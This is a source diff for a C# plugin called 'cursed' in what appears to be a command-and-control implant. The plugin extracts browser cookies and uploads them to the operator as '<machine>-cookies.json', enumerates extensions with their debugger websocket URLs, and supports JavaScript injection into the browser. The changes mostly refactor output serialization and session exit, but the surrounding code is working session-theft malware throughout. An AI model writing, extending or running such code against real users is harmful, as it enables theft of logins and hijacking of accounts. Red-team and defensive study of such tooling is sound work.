@@ -1,13 +1,57 @@
 ﻿using System.Collections.Concurrent;
-using Agent.Interfaces;
+using System.Reflection;
 using System.Text.Json;
+using System.Text.Json.Serialization;
+using Agent.Interfaces;
 using Agent.Models;
 using Agent.Utilities;
-using System.Reflection;
 using cursed.Finders;
 
 namespace Agent
 {
+    internal sealed class CursedCookiesOutput
+    {
+        [JsonPropertyName("filename")]
+        public string Filename { get; set; } = string.Empty;
+
+        [JsonPropertyName("bytes")]
+        public int Bytes { get; set; }
+
+        [JsonPropertyName("downloaded")]
+        public bool Downloaded { get; set; }
+    }
+
+    internal sealed class CursedExtensionOutput
+    {
+        [JsonPropertyName("id")]
+        public string Id { get; set; } = string.Empty;
+
+        [JsonPropertyName("title")]
+        public string Title { get; set; } = string.Empty;
+
+        [JsonPropertyName("description")]
+        public string Description { get; set; } = string.Empty;
+
+        [JsonPropertyName("url")]
+        public string Url { get; set; } = string.Empty;
+
+        [JsonPropertyName("parent_id")]
+        public string ParentId { get; set; } = string.Empty;
+
+        [JsonPropertyName("devtools_frontend_url")]
+        public string DevtoolsFrontendUrl { get; set; } = string.Empty;
+
+        [JsonPropertyName("websocket_debugger_url")]
+        public string WebSocketDebuggerUrl { get; set; } = string.Empty;
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(CursedCookiesOutput))]
+    [JsonSerializable(typeof(List<CursedExtensionOutput>))]
+    [JsonSerializable(typeof(List<ChromeJsonObject>))]
+    internal partial class CursedJsonContext : JsonSerializerContext
+    {
+    }
     public partial class Plugin : IInteractivePlugin, IFilePlugin
     {
         public string Name => "cursed";
@@ -35,13 +79,13 @@ namespace Agent
             }
             catch (Exception e)
             {
-                messageManager.WriteLine($"Failed to parse arguments: {e.Message}", job.task.id, true, "error");
+                messageManager.WriteError(job.task.id, $"Failed to parse arguments: {e.Message}", "invalid_arguments");
                 return Task.CompletedTask;
             }
 
             if (args is null)
             {
-                messageManager.WriteLine("Invalid parameters.", job.task.id, true, "error");
+                messageManager.WriteError(job.task.id, "Invalid parameters.", "invalid_arguments");
                 return Task.CompletedTask;
             }
 
@@ -74,6 +118,7 @@ namespace Agent
                 return Task.CompletedTask;
             }
 
+            string filename = $"{Environment.MachineName}-cookies.json";
             DownloadTaskResponse dr = new DownloadTaskResponse()
             {
                 task_id = response.task_id,
@@ -81,12 +126,20 @@ namespace Agent
                 {
                     total_chunks = 1,
                     is_screenshot = false,
-                    filename = $"{Environment.MachineName}-cookies.json",
+                    filename = filename,
                     host = "",
                     chunk_num = 1,
                     chunk_data = Misc.Base64Encode(cookieData),
                     file_id = response.file_id,
                 },
+                user_output = JsonSerializer.Serialize(
+                    new CursedCookiesOutput
+                    {
+                        Filename = filename,
+                        Bytes = System.Text.Encoding.UTF8.GetByteCount(cookieData),
+                        Downloaded = true,
+                    },
+                    CursedJsonContext.Default.CursedCookiesOutput),
             };
 
             this.messageManager.AddTaskResponse(dr.ToJson());
@@ -105,6 +158,12 @@ namespace Agent
         {
             try
             {
+                if (message.message_type == InteractiveMessageType.Exit)
+                {
+                    ExitSession(message.task_id);
+                    return;
+                }
+
                 string user_input = Misc.Base64Decode(message.data).TrimEnd(Environment.NewLine.ToCharArray());
                 var inputParts = Misc.SplitCommandLine(user_input);
                 if (inputParts.Length == 0)
@@ -139,7 +198,19 @@ namespace Agent
                         break;
                     case "extensions":
                         var extensions = await GetExtensionsAsync(this.config, message.task_id);
-                        ReturnOutput(WireJson.Serialize(extensions), message.task_id);
+                        var extensionOutputs = extensions.Select(ext => new CursedExtensionOutput
+                        {
+                            Id = ext.id ?? string.Empty,
+                            Title = ext.title ?? string.Empty,
+                            Description = ext.description ?? string.Empty,
+                            Url = ext.url ?? string.Empty,
+                            ParentId = ext.parentId ?? string.Empty,
+                            DevtoolsFrontendUrl = ext.devtoolsFrontendUrl ?? string.Empty,
+                            WebSocketDebuggerUrl = ext.webSocketDebuggerUrl ?? string.Empty,
+                        }).ToList();
+                        ReturnOutput(
+                            JsonSerializer.Serialize(extensionOutputs, CursedJsonContext.Default.ListCursedExtensionOutput),
+                            message.task_id);
                         break;
                     case "inject-js":
                         if (inputParts.Length < 3)
@@ -169,13 +240,7 @@ namespace Agent
                         ReturnOutput($"{inputParts[1]} spawned and listening on port {this.config.debug_port}", message.task_id);
                         break;
                     case "exit":
-                        this.config = new CursedConfig();
-                        this.messageManager.AddInteractMessage(new InteractMessage()
-                        {
-                            task_id = message.task_id,
-                            data = Misc.Base64Encode("Exited."),
-                            message_type = InteractiveMessageType.Exit,
-                        });
+                        ExitSession(message.task_id);
                         break;
                     case "help":
                         this.messageManager.AddInteractMessage(new InteractMessage()
@@ -471,6 +536,17 @@ namespace Agent
                 },
                 task_id = task_id,
             }.ToJson());
+        }
+        private void ExitSession(string task_id)
+        {
+            this.config = new CursedConfig();
+            this.messageManager.AddInteractMessage(new InteractMessage()
+            {
+                task_id = task_id,
+                data = Misc.Base64Encode("Exited."),
+                message_type = InteractiveMessageType.Exit,
+            });
+            this.messageManager.WriteComplete(task_id);
         }
         private void ReturnOutput(string message, string task_id)
         {
